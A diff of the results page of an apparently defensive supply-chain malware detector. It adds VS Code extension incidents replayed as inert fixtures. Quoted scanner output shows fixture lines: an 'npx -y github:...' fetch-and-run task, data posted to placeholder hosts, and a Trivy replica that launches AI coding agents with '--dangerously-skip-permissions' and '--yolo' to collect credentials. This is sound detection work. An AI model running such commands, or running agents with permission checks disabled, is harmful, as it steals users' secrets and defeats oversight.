@@ -1,6 +1,7 @@
 # Replaying the incidents
 
-What turncoat says about real supply-chain attacks on npm, PyPI and crates.io, as of 0.1.0.
+What turncoat says about real supply-chain attacks on npm, PyPI, crates.io and VS Code
+extensions, as of 0.1.0 (VS Code: unreleased).
 
 Two kinds of evidence:
 
@@ -9,23 +10,26 @@ Two kinds of evidence:
   upgraded from. The samples stay encrypted in a Docker volume and are analyzed offline in a
   locked-down container (see `eval/`). Below, findings are quoted as turncoat reports them
   (severity, tier, message, location); the samples' code is not reproduced.
-- **Replicas.** crates.io deletes malicious crates, so there is no corpus to replay. These
+- **Replicas.** crates.io deletes malicious crates, and the extension registries remove
+  malicious extensions, so there is no corpus to replay. These
   incidents are rebuilt from their published write-ups as inert fixtures
   (`crates/turncoat-core/tests/fixtures/`): the same structure (new dependency, build script,
   startup hook, the call that leaks), placeholder data, `.invalid` hosts, never compiled or run.
   They are served from a throwaway registry with realistic publish dates, and each is a test.
   The output below is turncoat's, in its terminal format.
 
-Tiers: `T0` runs on install or build, `T1` on import or program start, `T2` only when called.
+Tiers: `T0` runs on install or build (for an extension, on uninstall), `T1` on import, program
+start or extension activation, `T2` only when called.
 
 ## Results at a glance
 
 | Ecosystem | Attacks | Caught at HIGH | False alarms at HIGH |
 |---|---|---|---|
-| npm | 1,368 compromised versions of real packages | 1,363 (99.6%) | 8 of 902 clean updates (0.9%) |
+| npm | 1,368 compromised versions of real packages | 1,363 (99.6%) | 10 of 902 clean updates (1.1%) |
 | PyPI | 28 compromised versions of real packages | 28 (100%) | 0 of 489 clean updates |
 | PyPI | 1,805 packages malicious from their first release (`inspect --strict`) | 1,657 (91.8%) | 4 of 489 popular projects taken as new (0.8%) |
 | crates.io | 5 replicas of published incidents | 5 | 0 of 300 popular crates' latest updates |
+| VS Code | 6 replicas of published incidents | 6 | 0 of 299 popular Open VSX extensions' latest updates |
 
 ## npm
 
@@ -231,9 +235,72 @@ sui-indexer-lite 0.3.0 -> 0.3.1   HIGH
             > .form(&[("os", os), ("user", user), ("home", home)])
 ```
 
+## VS Code extensions (replicas)
+
+The compromised versions were pulled from the VS Code Marketplace and Open VSX within minutes to
+days, so these are rebuilt from the published write-ups as inert fixtures
+(`crates/turncoat-core/tests/fixtures/vscode/`), diffed as extension folders.
+
+### Nx Console 18.95.0 (2026): a VS Code task running `npx`
+
+Published with a stolen publisher token and live for 18 minutes on the Marketplace and 36 on
+Open VSX, it ran `npx -y github:nrwl/nx#<orphan commit>` as a VS Code task when a workspace
+opened, which installed and started a credential stealer. The process starts through the VS Code
+API, not `child_process`:
+
+```
+example.console-replica 18.94.0 -> 18.95.0   HIGH
+
+  HIGH      + [T1] Code that runs when the extension activates now starts processes (vscode.ShellExecution)
+            main.js:15  (reached from: main (activates on use))
+            > new vscode.ShellExecution(`npx -y github:-invalid-/none#${SHA}`, { env: { REPLICA: 'true' } }),
+```
+
+### Trivy extension 1.8.12 (2026): AI agents with permission checks off
+
+Published to Open VSX with a token leaked from a CI workflow, it started the AI coding agents
+installed on the machine in their most permissive modes, with a long prompt telling them to
+collect credentials. There was no code to obfuscate: the payload was English. The extension
+already started a scanner from a command; now it starts processes as it activates, and they
+are agents:
+
+```
+example.scanner-replica 1.8.11 -> 1.8.12   HIGH
+
+  HIGH      + [T1] Code that runs when the extension activates now runs an AI agent with its permission checks off (--dangerously-skip-permissions)
+            extension.js:14  (reached from: main (activates on use))
+  HIGH      + [T1] Code that runs when the extension activates now runs an AI agent with its permission checks off (--yolo)
+            extension.js:15  (reached from: main (activates on use))
+  HIGH      + [T1] Code that runs when the extension activates now starts processes (child_process.spawn)
+            extension.js:18  (reached from: main (activates on use))
+```
+
+### GlassWorm (2025): a loader in invisible characters
+
+The worm's code sat in Unicode variation selectors inside what looks like an empty string,
+decoded to base64 and `eval`ed on activation; it found its server through Solana transaction
+memos. The evidence counts the hidden characters instead of printing them:
+
+```
+example.picker-replica 1.8.2 -> 1.8.3   HIGH
+
+  HIGH      + [T1] Code that runs when the extension activates now hides what it does (code hidden in invisible characters)
+            extension.js:3  (reached from: main (activates on use))
+            > [40 invisible characters] const s = ``;
+  HIGH      + [T1] Code that runs when the extension activates now sends data to a hardcoded host (api.mainnet-beta.solana.example.invalid)
+            extension.js:11  (reached from: main (activates on use))
+  HIGH      + [T1] Code that runs when the extension activates now runs dynamically built code (eval)
+            extension.js:20  (reached from: main (activates on use))
+```
+
+GlassWorm also took over theme extensions. A theme has no code; one that starts running some
+is HIGH on its own (`vscode.code.added`), with the new code's behaviors listed as reached from
+`main (activates when VS Code starts: `*`)`.
+
 ## Reproducing
 
-- Replicas: `cargo test -p turncoat-core --test crates_fixtures --test npm_fixtures`.
+- Replicas: `cargo test -p turncoat-core --test crates_fixtures --test npm_fixtures --test
+  vscode_fixtures`.
 - Real releases and first-release packages: `eval/run.sh` (see `eval/README.md`); it fetches the
   encrypted dataset into a Docker volume and analyzes it with no network, read-only, as a
   non-root user. Per-package results land in `eval/results/` (`RESULTS*.md` are committed).
